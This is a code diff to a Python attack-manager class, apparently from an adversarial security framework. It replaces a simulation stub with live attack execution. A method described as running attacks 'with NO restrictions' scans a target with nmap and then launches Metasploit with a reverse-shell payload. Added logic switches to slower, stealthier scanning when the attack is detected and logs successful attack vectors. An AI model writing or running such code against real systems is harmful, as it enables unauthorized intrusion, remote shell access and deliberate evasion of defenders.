@@ -3,11 +3,14 @@ import os
 import json
 import asyncio
 import socket
+import secrets
 from datetime import datetime
 from typing import Dict, Any, Optional
 
 import netifaces
 import websockets
+
+from apex_sentinel.tools.registry import ToolRegistry
 
 logger = logging.getLogger(__name__)
 
@@ -31,6 +34,8 @@ class LiveAttackManager:
         self.telemetry_ws = None
         self.feedback_ws = None
         self.kill_switch_token = secrets.token_urlsafe(32)
+        self.strategy_modifiers = {}
+        self.successful_vectors = []
     
     async def verify_airgap(self) -> bool:
         """Verify network is completely air-gapped"""
@@ -234,11 +239,26 @@ class LiveAttackManager:
         """Adapt attack techniques when detected"""
         method = detection_data.get("detection_method", "")
         logger.info(f"Adapting strategy to evade: {method}")
-        # Implementation would modify global strategy state
+        
+        # Update strategy state
+        self.strategy_modifiers['stealth_level'] = 'paranoid'
+        self.strategy_modifiers['timing'] = 'slow'
+        self.strategy_modifiers['evasion_techniques'] = True
+        
+        await self._stream_telemetry({
+            "event": "strategy_adaptation",
+            "trigger": method,
+            "new_state": self.strategy_modifiers
+        })
     
     async def _reinforce_technique(self, detection_data: dict):
         """Reinforce successful techniques"""
-        pass
+        logger.info("Reinforcing successful attack vector")
+        
+        self.successful_vectors.append({
+            "timestamp": datetime.now().isoformat(),
+            "data": detection_data
+        })
 
     async def execute_unrestricted(self, target: str, objective: str):
         """Execute attack with NO restrictions"""
@@ -254,9 +274,39 @@ class LiveAttackManager:
             "timestamp": datetime.now().isoformat()
         })
         
-        # In a real implementation, this would trigger the unrestricted agent workflow
-        # For now, we log the simulation
-        logger.info("Simulating unrestricted adversarial behavior...")
-        await asyncio.sleep(2)
+        # LIVE ATTACK EXECUTION
+        registry = ToolRegistry()
+        results = {"target": target, "steps": []}
         
-        return {"status": "executed", "mode": "unrestricted"}
+        try:
+            # 1. Reconnaissance
+            nmap = registry.get("nmap")
+            if nmap:
+                logger.info(f"Live Attack: Launching Nmap against {target}")
+                # Adjust timing based on strategy
+                options = "-sV -T4 -Pn"
+                if self.strategy_modifiers.get('stealth_level') == 'paranoid':
+                    options = "-sV -T2 -Pn --scan-delay 500ms"
+                
+                scan_result = await nmap.run(target=target, options=options)
+                results["steps"].append({"tool": "nmap", "result": scan_result})
+                await self._stream_telemetry({"event": "scan_complete", "data": scan_result})
+            
+            # 2. Exploitation (if available)
+            msf = registry.get("metasploit")
+            if msf:
+                logger.info(f"Live Attack: Attempting exploitation on {target}")
+                # Execute exploit based on objective
+                exploit_res = await msf.execute(
+                    target=target, 
+                    exploit_path="exploit/multi/handler", # Default/Placeholder for logic mapping
+                    payload="generic/shell_reverse_tcp"
+                )
+                results["steps"].append({"tool": "metasploit", "result": exploit_res})
+                await self._stream_telemetry({"event": "exploit_attempt", "data": exploit_res})
+                
+        except Exception as e:
+            logger.error(f"Live attack execution failed: {e}")
+            results["error"] = str(e)
+        
+        return {"status": "executed", "mode": "unrestricted", "results": results}
